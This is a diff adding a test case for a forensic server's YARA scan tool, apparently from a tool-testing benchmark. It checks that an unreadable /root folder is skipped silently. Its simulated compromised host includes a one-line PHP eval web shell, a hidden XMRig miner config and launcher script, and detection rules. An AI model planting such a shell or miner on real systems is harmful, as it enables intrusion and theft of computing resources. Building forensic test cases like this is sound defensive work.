@@ -1,0 +1,108 @@
+# Matrix case P4095-076: yara_scan collects target files with walk_dir
+# (yara_scan.rs 223-248), which returns silently when read_dir fails, so a
+# folder it cannot list is skipped and counted nowhere; only a file whose scan
+# fails is counted, in scan_errors.
+# The target is web01's root filesystem as a non-root analysis process sees a
+# mounted Linux image: /root is 0700 and /etc/shadow 0640, both owned by root.
+# The bench runs the server as the invoking user and cannot give files another
+# owner, so the two are mode 000 here, which a non-root process meets the same
+# way (root's 0700 folder cannot be listed, root:shadow 0640 cannot be read).
+# /root holds the attacker's XMRig config; the web root holds a PHP web shell.
+case_id: P4095-076
+problem: P4095
+server: verdict-dfir
+variant: verdict-dfir-acada5c
+commit: acada5c6b91545639d5a470ba0d92c0e29e73063
+display: response
+level: mcp
+realism: common
+realism_ko: "리눅스 이미지를 마운트해 일반 사용자로 검사하면 /root처럼 root 전용 폴더는 열 수 없다. 공격자 도구는 이런 폴더에 자주 있다."
+coverage: "partial: root's 0700 /root and root:shadow 0640 /etc/shadow are mode 000 folders and files of the invoking user (the bench cannot change owners)"
+coverage_ko: "root 소유 0700 폴더와 0640 파일 대신, 실행 사용자 소유의 권한 000 폴더와 파일을 썼다(벤치는 소유자를 바꿀 수 없다)."
+summary: "yara_scan over web01's root filesystem reports the web shell match, files_scanned 6 and scan_errors 1 (the unreadable /etc/shadow), and says nothing of /root, a folder it could not list, where the XMRig config the rules match sits; a skipped folder is counted nowhere."
+summary_ko: "열 수 없는 /root 폴더를 `yara_scan`이 조용히 건너뛴다. 읽지 못한 파일은 `scan_errors`로 세지만, 폴더는 어디에도 세지 않는다. 그 안의 채굴기 설정은 검사되지 않는다."
+symptom_ko: "응답은 웹셸 일치 1건, `files_scanned: 6`, `scan_errors: 1`이다. 오류 1건은 읽지 못한 /etc/shadow다. /root 아래 파일 2개는 검사 수에도 오류 수에도 없다. 그 안의 XMRig 설정은 규칙에 걸리는 파일이다."
+expected_ko: "열지 못한 폴더도 오류로 세고 경로를 알려야 한다. 검사하지 못한 범위가 응답에서 보여야 한다."
+impact_ko: "모델은 파일 시스템 전체를 검사했고 오류는 shadow 하나라고 볼 수 있다. /root의 채굴기를 놓치고, 웹셸 하나만 있는 침해로 정리할 수 있다."
+setup_ko: "web01의 루트 파일 시스템을 마운트한 모습으로 만들었다. 웹 루트에 PHP 웹셸이 있다. /root/.cache 아래에 공격자가 둔 XMRig 설정이 있다. /root와 /etc/shadow는 일반 사용자가 열 수 없다."
+fixture:
+  - path: rules/linux_threats.yar
+    root: db
+    text: |
+      rule XMRig_Config
+      {
+          strings:
+              $a = "\"donate-level\"" ascii
+              $b = "stratum+tcp://" ascii
+          condition:
+              all of them
+      }
+      rule PHP_Eval_Post_Webshell
+      {
+          strings:
+              $e = /eval\s*\(\s*base64_decode\s*\(\s*\$_POST/ ascii
+          condition:
+              $e
+      }
+  - path: web01/etc/passwd
+    text: |
+      root:x:0:0:root:/root:/bin/bash
+      www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+      alice:x:1000:1000:Alice,,,:/home/alice:/bin/bash
+  - path: web01/etc/shadow
+    mode: "000"
+    text: |
+      root:$6$Hm3pQ2xT$Qk1q8gk0l0oZ0b2ZQdV6x0c9S2p4r1sZbq8yWm0vY7aJk3n5Lr2T1uPz9eX4cV6bN8mA0sD2fG4hJ6kL8zX0c.:20412:0:99999:7:::
+      www-data:*:20412:0:99999:7:::
+      alice:$6$Rt7wQ9yU$Xz2c4v6b8n0m2a4s6d8f0g2h4j6k8l0q2w4e6r8t0y2u4i6o8p0a2s4d6f8g0h2j4k6l8z0x2c4v6b8n0m2.:20412:0:99999:7:::
+  - path: web01/var/www/html/index.php
+    text: |
+      <?php
+      header('Location: /login.php');
+  - path: web01/var/www/html/up.php
+    text: |
+      <?php @eval(base64_decode($_POST['z0'])); ?>
+  - path: web01/var/log/apache2/access.log
+    text: |
+      203.0.113.9 - - [20/Nov/2026:10:04:12 +0000] "POST /up.php HTTP/1.1" 200 5 "-" "Mozilla/5.0"
+      203.0.113.9 - - [20/Nov/2026:10:05:40 +0000] "POST /up.php HTTP/1.1" 200 1187 "-" "Mozilla/5.0"
+  - path: web01/home/alice/.bash_history
+    text: |
+      sudo -i
+      ls -la /var/www/html
+  - path: web01/root/.cache/.kswapd/config.json
+    text: |
+      {
+          "autosave": true,
+          "donate-level": 0,
+          "cpu": {"enabled": true, "max-threads-hint": 75},
+          "pools": [
+              {"url": "stratum+tcp://pool.supportxmr.example:3333", "user": "4AdUndXHHZ6cfufTMvppY6JwXNouMBzSkbLYfpAV5Usx3skxNgYeYTRj5UzqtReoS44qo9mtmXCqY45DJ852K5Jv2684Rge", "pass": "web01", "keepalive": true}
+          ],
+          "background": true
+      }
+  - path: web01/root/.cache/.kswapd/run.sh
+    text: |
+      #!/bin/sh
+      cd /root/.cache/.kswapd && nohup ./kswapd -c config.json >/dev/null 2>&1 &
+  - path: web01/root
+    dir: true
+    mode: "000"
+steps:
+  - tool: yara_scan
+    note_ko: "결함 호출: 루트 파일 시스템 전체를 YARA로 검사"
+    args:
+      case_id: 8c1d2e3f-4a5b-4c6d-9e7f-0a1b2c3d4e5f
+      target_path: ${EVIDENCE}/web01
+      rules_path: ${DB_DIR}/rules/linux_threats.yar
+      recursive: true
+expect:
+  - step: 1
+    note_ko: "웹셸은 찾는다"
+    contains: '"rule_name":"PHP_Eval_Post_Webshell"'
+  - step: 1
+    note_ko: "검사 6개, 오류 1개(shadow)뿐이다. /root 아래 2개는 어디에도 세지 않는다"
+    regex: '"files_scanned":6,"rules_compiled":1,"scan_errors":1\}$'
+  - step: 1
+    note_ko: "/root의 채굴기 설정은 결과에 없다"
+    not_contains: "XMRig_Config"
